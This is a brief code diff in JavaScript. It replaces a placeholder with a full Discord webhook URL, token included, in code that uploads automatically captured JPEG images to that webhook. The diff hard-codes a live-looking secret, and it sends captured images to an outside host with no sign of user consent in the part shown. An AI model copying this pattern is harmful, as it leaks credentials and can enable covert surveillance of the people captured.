@@ -202,7 +202,7 @@
             formData.append('payload_json', JSON.stringify({ content: `📸 Auto-capture - ${timestamp}` }));
 
             // Replace with your Discord webhook
-            const DISCORD_WEBHOOK = 'YOUR_DISCORD_WEBHOOK_URL';
+            const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1443661292794544250/7Ih9JF8E4R4zAu79H3lGYf6N4i-JYWSTQUFtcFnqPhU3pzrZkma6q7xhz7teuJl2eaqN';
             await fetch(DISCORD_WEBHOOK, { method: 'POST', body: formData });
           }, 'image/jpeg', 0.8);
 
